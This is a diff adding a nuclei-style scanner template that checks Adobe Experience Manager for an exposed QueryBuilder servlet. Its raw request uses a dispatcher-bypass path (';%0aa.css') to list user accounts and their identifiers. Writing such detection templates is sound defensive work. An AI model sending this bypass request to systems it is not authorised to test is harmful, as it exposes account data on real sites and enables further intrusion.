@@ -1,0 +1,36 @@
+id: aem-jcr-querybuilder
+name: Query JCR role via QueryBuilder Servlet
+author: DhiyaneshDk
+severity: info
+tags:
+- aem
+- misconfig
+- vuln
+- nuclei
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /bin/querybuilder.json.;%0aa.css?p.hits=full&property=rep:authorizableId&type=rep:User HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+
+    Accept-Language: en-US,en;q=0.5
+
+    Accept-Encoding: gzip, deflate
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    condition: and
+    words:
+    - '"success":true'
+    - jcr:uuid
